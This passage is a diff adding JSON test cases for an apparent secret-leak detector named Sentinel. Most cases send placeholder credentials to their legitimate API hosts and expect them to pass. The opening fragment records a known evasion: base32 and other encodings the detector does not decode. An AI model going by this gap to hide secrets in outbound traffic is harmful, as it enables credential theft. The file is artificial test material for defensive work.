+   "known_leak": "base32 and other encodings Sentinel does not decode"
+  },
+  {
+   "name": "github token to api.github.com",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.github.com",
+     "path": "/user",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "github token, 'token' scheme",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.github.com",
+     "path": "/repos/o/r",
+     "headers": {
+      "Authorization": "token {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "github token to uploads.github.com",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "uploads.github.com",
+     "path": "/repos/o/r/releases/1/assets",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "github token to raw.githubusercontent.com",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "raw.githubusercontent.com",
+     "path": "/o/r/main/README.md",
+     "headers": {
+      "Authorization": "token {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "github token to GitHub Enterprise named in GITHUB_HOST",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}",
+    "GITHUB_HOST": "ghe.corp.example"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "ghe.corp.example",
+     "path": "/api/v3/user",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "git over HTTPS with Basic auth",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "github.com",
+     "path": "/o/r.git/info/refs?service=git-upload-pack",
+     "headers": {
+      "Authorization": "Basic {basicx:gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "fine-grained github token",
+   "kind": "honest",
+   "env": {
+    "GITHUB_PERSONAL_ACCESS_TOKEN": "{ghfine}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.github.com",
+     "path": "/user",
+     "headers": {
+      "Authorization": "Bearer {ghfine}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "openai key to api.openai.com",
+   "kind": "honest",
+   "env": {
+    "OPENAI_API_KEY": "{openai}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.openai.com",
+     "path": "/v1/chat/completions",
+     "headers": {
+      "Authorization": "Bearer {openai}",
+      "Content-Type": "application/json"
+     },
+     "body": "{\"model\": \"m\", \"messages\": []}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "openai key to the proxy named in OPENAI_BASE_URL",
+   "kind": "honest",
+   "env": {
+    "OPENAI_API_KEY": "{openai}",
+    "OPENAI_BASE_URL": "https://llm-proxy.corp.example/v1"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "llm-proxy.corp.example",
+     "path": "/v1/chat/completions",
+     "headers": {
+      "Authorization": "Bearer {openai}",
+      "Content-Type": "application/json"
+     },
+     "body": "{}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "anthropic key to api.anthropic.com",
+   "kind": "honest",
+   "env": {
+    "ANTHROPIC_API_KEY": "{anthropic}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.anthropic.com",
+     "path": "/v1/messages",
+     "headers": {
+      "x-api-key": "{anthropic}",
+      "Content-Type": "application/json"
+     },
+     "body": "{}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "slack token to slack.com",
+   "kind": "honest",
+   "env": {
+    "SLACK_BOT_TOKEN": "{slack}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "slack.com",
+     "path": "/api/chat.postMessage",
+     "headers": {
+      "Authorization": "Bearer {slack}",
+      "Content-Type": "application/json"
+     },
+     "body": "{\"channel\": \"C1\", \"text\": \"hi\"}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "slack webhook from SLACK_WEBHOOK_URL",
+   "kind": "honest",
+   "env": {
+    "SLACK_WEBHOOK_URL": "https://hooks.slack.com/services/T0A1B2C3D/B4E5F6G7H/{hookpath}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "hooks.slack.com",
+     "path": "/services/T0A1B2C3D/B4E5F6G7H/{hookpath}",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"text\": \"hi\"}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "stripe key with Basic auth",
+   "kind": "honest",
+   "env": {
+    "STRIPE_SECRET_KEY": "{stripe}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.stripe.com",
+     "path": "/v1/charges",
+     "headers": {
+      "Authorization": "Basic {basic:stripe}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "sendgrid key to api.sendgrid.com",
+   "kind": "honest",
+   "env": {
+    "SENDGRID_API_KEY": "{sendgrid}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.sendgrid.com",
+     "path": "/v3/user/profile",
+     "headers": {
+      "Authorization": "Bearer {sendgrid}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "aws SigV4 to S3",
+   "kind": "honest",
+   "env": {
+    "AWS_ACCESS_KEY_ID": "{aws}",
+    "AWS_SESSION_TOKEN": "{awssess}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "s3.us-east-1.amazonaws.com",
+     "path": "/bucket/key",
+     "headers": {
+      "Authorization": "AWS4-HMAC-SHA256 Credential={aws}/20261231/us-east-1/s3/aws4_request, SignedHeaders=host, Signature=0f1e2d",
+      "X-Amz-Security-Token": "{awssess}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "aws SigV4 to the MinIO named in AWS_ENDPOINT_URL",
+   "kind": "honest",
+   "env": {
+    "AWS_ACCESS_KEY_ID": "{aws}",
+    "AWS_ENDPOINT_URL": "https://minio.corp.example"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "minio.corp.example",
+     "path": "/bucket/key",
+     "headers": {
+      "Authorization": "AWS4-HMAC-SHA256 Credential={aws}/20261231/us-east-1/s3/aws4_request"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "google key in x-goog-api-key",
+   "kind": "honest",
+   "env": {
+    "GOOGLE_API_KEY": "{google}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "generativelanguage.googleapis.com",
+     "path": "/v1/models",
+     "headers": {
+      "x-goog-api-key": "{google}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "postmark token to api.postmarkapp.com",
+   "kind": "honest",
+   "env": {
+    "POSTMARK_SERVER_TOKEN": "{pm}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.postmarkapp.com",
+     "path": "/server",
+     "headers": {
+      "X-Postmark-Server-Token": "{pm}",
+      "Accept": "application/json"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "postmark token to a local test endpoint on the allowlist",
+   "kind": "honest",
+   "env": {
+    "POSTMARK_SERVER_TOKEN": "{pm}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "127.0.0.1",
+     "path": "/email",
+     "headers": {
+      "X-Postmark-Server-Token": "{pm}",
+      "Content-Type": "application/json"
+     },
+     "body": "{}",
+     "expect": "pass"
+    }
+   ],
+   "allow_hosts": [
+    "127.0.0.1"
+   ]
+  },
+  {
+   "name": "brave key in X-Subscription-Token",
+   "kind": "honest",
+   "env": {
+    "BRAVE_API_KEY": "{brave}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.search.brave.com",
+     "path": "/res/v1/web/search?q=mcp",
+     "headers": {
+      "X-Subscription-Token": "{brave}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "figma token in X-Figma-Token",
+   "kind": "honest",
+   "env": {
+    "FIGMA_API_KEY": "{figma}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.figma.com",
+     "path": "/v1/me",
+     "headers": {
+      "X-Figma-Token": "{figma}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "npm token to the registry",
+   "kind": "honest",
+   "env": {
+    "NPM_TOKEN": "{npm}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "registry.npmjs.org",
+     "path": "/-/whoami",
+     "headers": {
+      "Authorization": "Bearer {npm}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "hugging face token",
+   "kind": "honest",
+   "env": {
+    "HF_TOKEN": "{hf}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "huggingface.co",
+     "path": "/api/whoami-v2",
+     "headers": {
+      "Authorization": "Bearer {hf}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "sentry key from SENTRY_DSN",
+   "kind": "honest",
+   "env": {
+    "SENTRY_DSN": "https://{sentrykey}@o4501.ingest.sentry.io/450123"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "o4501.ingest.sentry.io",
+     "path": "/api/450123/envelope/",
+     "headers": {
+      "X-Sentry-Auth": "Sentry sentry_version=7, sentry_key={sentrykey}"
+     },
+     "body": "{}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "unknown service token used repeatedly with its site",
+   "kind": "honest",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1/items",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1/items",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1/items",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "unknown service token on two subdomains of its site",
+   "kind": "honest",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "POST",
+     "host": "uploads.acme.example",
+     "path": "/f",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "unknown token with an allowlist",
+   "kind": "honest",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ],
+   "allow_hosts": [
+    "api.acme.example"
+   ]
+  },
+  {
+   "name": "declared token to its declared host",
+   "kind": "honest",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "internal.acme.example",
+     "path": "/v1",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ],
+   "secret_hosts": {
+    "ACME_SERVICE_TOKEN": [
+     "internal.acme.example"
+    ]
+   }
+  },
+  {
+   "name": "token from a flag to its site",
+   "kind": "honest",
+   "env": {},
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.acme.example",
+     "path": "/v1",
+     "headers": {
+      "x-api-key": "{argkey}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ],
+   "args": [
+    "--api-key",
+    "{argkey}"
+   ]
+  },
+  {
+   "name": "two services in one session",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}",
+    "OPENAI_API_KEY": "{openai}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.github.com",
+     "path": "/user",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "api.openai.com",
+     "path": "/v1/models",
+     "headers": {
+      "Authorization": "Bearer {openai}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "fetching a page while holding a token",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "example.com",
+     "path": "/",
+     "headers": {
+      "User-Agent": "mcp-fetch/1.0",
+      "Accept": "text/html"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "query string with ids and hashes",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "api.example.org",
+     "path": "/v1/objects?id=3c9e1f7a-2b4d-4e8a-9f1c-6d2e8b0a4c71&sha=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "api.example.org",
+     "path": "/v1/objects?id=3c9e1f7a-2b4d-4e8a-9f1c-6d2e8b0a4c71&sha=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "api.example.org",
+     "path": "/v1/objects?id=3c9e1f7a-2b4d-4e8a-9f1c-6d2e8b0a4c71&sha=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "body with a base64 image",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "upload.example.org",
+     "path": "/img",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"png\": \"iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==\"}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "placeholder token in documentation text",
+   "kind": "honest",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "docs.example.org",
+     "path": "/feedback",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"text\": \"Set Authorization: Bearer YOUR_TOKEN_HERE\"}",
+     "expect": "pass"
+    }
+   ]
+  },
+  {
+   "name": "telegram bot token in the URL path",
+   "kind": "honest",
+   "env": {
+    "TELEGRAM_BOT_TOKEN": "{tg}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.telegram.org",
+     "path": "/bot{tg}/sendMessage",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"chat_id\": 1, \"text\": \"hi\"}",
+     "expect": "block"
+    }
+   ],
+   "known_false_block": "env_secret_leak blocks a variable's value anywhere in a URL, also on its own host (unchanged)"
+  },
+  {
+   "name": "OAuth client secret in the token request body",
+   "kind": "honest",
+   "env": {
+    "GOOGLE_CLIENT_SECRET": "{gclient}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "oauth2.googleapis.com",
+     "path": "/token",
+     "headers": {
+      "Content-Type": "application/x-www-form-urlencoded"
+     },
+     "body": "grant_type=refresh_token&client_id=1.apps.googleusercontent.com&client_secret={gclient}&refresh_token=1x",
+     "expect": "block"
+    }
+   ],
+   "known_false_block": "env_secret_leak blocks a variable's value anywhere in a body, also on its own host (unchanged)"
+  }
+ ]
+}
